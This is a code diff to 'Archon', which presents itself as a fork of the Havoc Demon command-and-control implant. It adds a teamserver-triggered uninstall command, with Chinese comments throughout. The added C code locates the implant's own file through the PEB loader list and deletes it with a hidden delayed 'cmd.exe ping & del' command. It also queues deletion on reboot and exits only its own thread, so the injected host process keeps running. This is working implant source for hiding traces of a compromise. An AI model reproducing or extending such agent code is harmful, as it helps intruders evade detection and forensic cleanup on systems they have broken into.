@@ -70,6 +70,7 @@ SEC_DATA DEMON_COMMAND DemonCommands[] = {
         { .ID = DEMON_COMMAND_SOCKET,                   .Function = CommandSocket                   },
         { .ID = DEMON_COMMAND_KERBEROS,                 .Function = CommandKerberos                 },
         { .ID = DEMON_COMMAND_MEM_FILE,                 .Function = CommandMemFile                  },
+        { .ID = DEMON_COMMAND_UNINSTALL,                .Function = CommandUninstall                },
         { .ID = DEMON_EXIT,                             .Function = CommandExit                     },
 
         // End
@@ -3360,6 +3361,236 @@ VOID KillDate( )
     CommandExit( NULL );
 }
 
+/* ============================================================================
+ * 卸载命令（3010）
+ *
+ * 与 Specter / Phantom 共用同一份载荷格式（全部小端，共 8 字节，可截断）：
+ *   [flags: u32][delay_seconds: u32]
+ * flags 位：1=清持久化、2=删自身、4=回包后退出。
+ *
+ * Archon 是 Demon 的 C/ASM 分支，和原版 Demon 一样不写入任何持久化项，
+ * 因此「清持久化」只回报一句说明，不算失败。
+ *
+ * 自删除路径的选取是这里最关键的一点：PEB 里的 ImagePathName 是「宿主进程」
+ * 的镜像路径。Archon 注入到记事本时那是 notepad.exe，直接删会破坏系统组件。
+ * 因此这里改为遍历 PEB 的模块链表，找到 DllBase == Session.ModuleBase 的那一项，
+ * 取它自己的 FullDllName —— 这才是磁盘上真正的载荷文件。找不到说明是
+ * 反射式 shellcode，内存里没有对应文件，跳过删除即可。
+ * ========================================================================== */
+
+/* 位 0：清理持久化。Archon 无持久化项，置位时只回报说明。 */
+#define UNINSTALL_FLAG_REMOVE_PERSISTENCE   0x1
+/* 位 1：删除 Agent 自身的磁盘文件。 */
+#define UNINSTALL_FLAG_DELETE_SELF          0x2
+/* 位 2：回包发给 teamserver 之后退出。 */
+#define UNINSTALL_FLAG_EXIT_AFTER           0x4
+/* 默认动作：清持久化 + 删自身 + 回包后退出。 */
+#define UNINSTALL_DEFAULT_FLAGS             ( UNINSTALL_FLAG_REMOVE_PERSISTENCE | UNINSTALL_FLAG_DELETE_SELF | UNINSTALL_FLAG_EXIT_AFTER )
+/* 默认自删除延迟，单位秒：给回包与落库留时间。 */
+#define UNINSTALL_DEFAULT_DELAY_SECONDS     3
+/* 自删除延迟上限，单位秒：与 Specter / Phantom 保持一致。 */
+#define UNINSTALL_MAX_DELAY_SECONDS         60
+/* 载荷参数总字节数：两个 u32。 */
+#define UNINSTALL_PARAM_BYTES               8
+/* 卸载回包文本缓冲区大小，单位字节；中文按 UTF-8 计算，1 KiB 足够。 */
+#define UNINSTALL_TEXT_BYTES                1024
+/* 自删除命令行缓冲区大小，单位 WCHAR；MAX_PATH 加固定命令与参数余量。 */
+#define UNINSTALL_CMDLINE_CHARS             ( MAX_PATH + 128 )
+/* 模块链表遍历上限：防止异常模块破坏链表导致死循环。 */
+#define UNINSTALL_MODULE_SCAN_LIMIT         4096
+/* 退出方式 1：只退出当前线程，注入场景下不牵连宿主进程。 */
+#define UNINSTALL_EXIT_METHOD_THREAD        1
+
+/* 在固定大小缓冲区末尾追加一段 UTF-8 文本；空间不足时截断。 */
+static UINT32 UninstallAppendText( PCHAR Buffer, UINT32 Capacity, UINT32 Offset, PCHAR Text )
+{
+    UINT32 Length = 0;
+
+    if ( ! Buffer || ! Text || Capacity == 0 || Offset >= Capacity - 1 )
+        return Offset;
+
+    Length = ( UINT32 ) StringLengthA( Text );
+
+    if ( Offset + Length > Capacity - 1 )
+        Length = ( Capacity - 1 ) - Offset;
+
+    MemCopy( Buffer + Offset, Text, Length );
+    Offset += Length;
+    Buffer[ Offset ] = 0;
+
+    return Offset;
+}
+
+/*
+ * 取 Agent 自身模块在磁盘上的完整路径。
+ * 成功返回 TRUE 并把 UTF-16 路径写进 Buffer；失败返回 FALSE（内存加载）。
+ */
+static BOOL UninstallOwnModulePath( PWCHAR Buffer, UINT32 BufferChars )
+{
+    PPEB                  Peb   = NULL;
+    PLIST_ENTRY           Head  = NULL;
+    PLIST_ENTRY           Entry = NULL;
+    PLDR_DATA_TABLE_ENTRY Ldr   = NULL;
+    UINT32                Chars = 0;
+
+    if ( ! Buffer || BufferChars < 2 )
+        return FALSE;
+
+    Buffer[ 0 ] = 0;
+
+    if ( ! Instance->Teb )
+        return FALSE;
+
+    Peb = Instance->Teb->ProcessEnvironmentBlock;
+    if ( ! Peb || ! Peb->Ldr || ! Instance->Session.ModuleBase )
+        return FALSE;
+
+    Head  = & Peb->Ldr->InLoadOrderModuleList;
+    Entry = Head->Flink;
+
+    for ( UINT32 Index = 0; Index < UNINSTALL_MODULE_SCAN_LIMIT && Entry && Entry != Head; Index++ )
+    {
+        Ldr = C_PTR( Entry );
+
+        if ( Ldr->DllBase == Instance->Session.ModuleBase &&
+             Ldr->FullDllName.Buffer && Ldr->FullDllName.Length > 0 )
+        {
+            Chars = Ldr->FullDllName.Length / sizeof( WCHAR );
+            if ( Chars > BufferChars - 1 )
+                Chars = BufferChars - 1;
+
+            MemCopy( Buffer, Ldr->FullDllName.Buffer, Chars * sizeof( WCHAR ) );
+            Buffer[ Chars ] = 0;
+            return TRUE;
+        }
+
+        Entry = Entry->Flink;
+    }
+
+    return FALSE;
+}
+
+VOID CommandUninstall( PPARSER Parser )
+{
+    UINT32   Flags     = UNINSTALL_DEFAULT_FLAGS;
+    UINT32   Delay     = UNINSTALL_DEFAULT_DELAY_SECONDS;
+    BOOL     Failed    = FALSE;
+    BOOL     ExitAfter = FALSE;
+    PCHAR    Text      = NULL;
+    UINT32   Offset    = 0;
+    PPACKAGE Package   = NULL;
+
+    Text = Instance->Win32.LocalAlloc( LPTR, UNINSTALL_TEXT_BYTES );
+    if ( ! Text )
+        return;
+
+    /* TaskParser 的 Endian 保持 FALSE，ParserGetInt32 直接按小端读取。 */
+    if ( Parser && Parser->Length >= UNINSTALL_PARAM_BYTES )
+    {
+        Flags = ( UINT32 ) ParserGetInt32( Parser );
+        Delay = ( UINT32 ) ParserGetInt32( Parser );
+    }
+
+    if ( Delay > UNINSTALL_MAX_DELAY_SECONDS )
+        Delay = UNINSTALL_MAX_DELAY_SECONDS;
+
+    PRINTF( "Uninstall => flags:[%x] delay:[%d]\n", Flags, Delay )
+
+    if ( Flags & UNINSTALL_FLAG_REMOVE_PERSISTENCE )
+        Offset = UninstallAppendText( Text, UNINSTALL_TEXT_BYTES, Offset, "持久化清理：Archon 没有内置持久化项，无需清理\n" );
+    else
+        Offset = UninstallAppendText( Text, UNINSTALL_TEXT_BYTES, Offset, "持久化清理：已跳过（flags 未置位）\n" );
+
+    if ( Flags & UNINSTALL_FLAG_DELETE_SELF )
+    {
+        WCHAR ModulePath[ MAX_PATH + 1 ] = { 0 };
+
+        if ( ! UninstallOwnModulePath( ModulePath, MAX_PATH + 1 ) )
+        {
+            /* 反射式加载：内存里没有可删除的磁盘文件，不算失败。 */
+            Offset = UninstallAppendText( Text, UNINSTALL_TEXT_BYTES, Offset, "自删除：跳过（当前为内存加载，磁盘上没有可删除的文件）\n" );
+        }
+        else
+        {
+            WCHAR               CmdLine[ UNINSTALL_CMDLINE_CHARS ] = { 0 };
+            PROCESS_INFORMATION ProcessInfo                         = { 0 };
+            BOOL                Spawned                             = FALSE;
+
+            /*
+             * 用 ping 延时：timeout.exe 需要可用的控制台输入句柄，在无窗口的
+             * 注入进程里会直接失败；ping 在所有 Windows 版本都可用。
+             * -n 是发送次数，第 1 次立即返回，之后每次约 1 秒，
+             * 所以等待 Delay 秒要传 Delay + 1。
+             */
+            Instance->Win32.swprintf_s(
+                CmdLine,
+                UNINSTALL_CMDLINE_CHARS,
+                L"cmd.exe /c ping -n %u 127.0.0.1 >nul & del /f /q \"%ls\"",
+                Delay + 1,
+                ModulePath
+            );
+
+            /* Piped = FALSE：不登记到 Job 表，Agent 线程退出时不会被 JobKill 杀掉。 */
+            Spawned = ProcessCreate( TRUE, NULL, CmdLine, CREATE_NO_WINDOW, &ProcessInfo, FALSE, NULL );
+
+            if ( Spawned )
+            {
+                SysNtClose( ProcessInfo.hThread );
+                SysNtClose( ProcessInfo.hProcess );
+                Offset = UninstallAppendText( Text, UNINSTALL_TEXT_BYTES, Offset, "自删除：已安排延迟删除自身文件\n" );
+            }
+            else
+            {
+                Failed = TRUE;
+                Offset = UninstallAppendText( Text, UNINSTALL_TEXT_BYTES, Offset, "自删除：失败（无法启动 cmd.exe）\n" );
+            }
+
+            /*
+             * 兜底：DLL 注入时文件被映像锁占用，cmd 要等宿主进程退出后才能删；
+             * 若最终仍失败，登记重启删除。失败不影响主路径结论。
+             */
+            if ( ! Instance->Win32.MoveFileExW( ModulePath, NULL, MOVEFILE_DELAY_UNTIL_REBOOT ) )
+                PRINTF( "MoveFileExW(MOVEFILE_DELAY_UNTIL_REBOOT) failed: %d\n", NtGetLastError() )
+        }
+    }
+    else
+    {
+        Offset = UninstallAppendText( Text, UNINSTALL_TEXT_BYTES, Offset, "自删除：已跳过（flags 未置位）\n" );
+    }
+
+    ExitAfter = ( ( Flags & UNINSTALL_FLAG_EXIT_AFTER ) != 0 ) && ! Failed;
+
+    if ( Flags & UNINSTALL_FLAG_EXIT_AFTER )
+    {
+        Offset = UninstallAppendText(
+            Text,
+            UNINSTALL_TEXT_BYTES,
+            Offset,
+            ExitAfter
+                ? "退出：回包后退出进程\n"
+                : "退出：已取消（存在失败项，Agent 保持运行以便重试）\n"
+        );
+    }
+
+    Package = PackageCreateWithRequestID( DEMON_OUTPUT, Instance->CurrentRequestID );
+    PackageAddString( Package, Text );
+    DATA_FREE( Text, UNINSTALL_TEXT_BYTES );
+    PackageTransmit( Package );
+
+    if ( ExitAfter )
+    {
+        PARSER ExitParser = { 0 };
+        UINT32 ExitMethod = UNINSTALL_EXIT_METHOD_THREAD;
+
+        /* CommandExit 会把 ExitMethod 原样带回 teamserver，然后不再返回。 */
+        ExitParser.Original = ( PCHAR ) & ExitMethod;
+        ExitParser.Buffer   = ( PCHAR ) & ExitMethod;
+        ExitParser.Size     = sizeof( ExitMethod );
+        ExitParser.Length   = sizeof( ExitMethod );
+
+        CommandExit( & ExitParser );
+    }
+}
 // TODO: rewrite this. disconnect all pivots. kill our threads. release memory and free itself.
 VOID CommandExit( PPARSER Parser )
 {
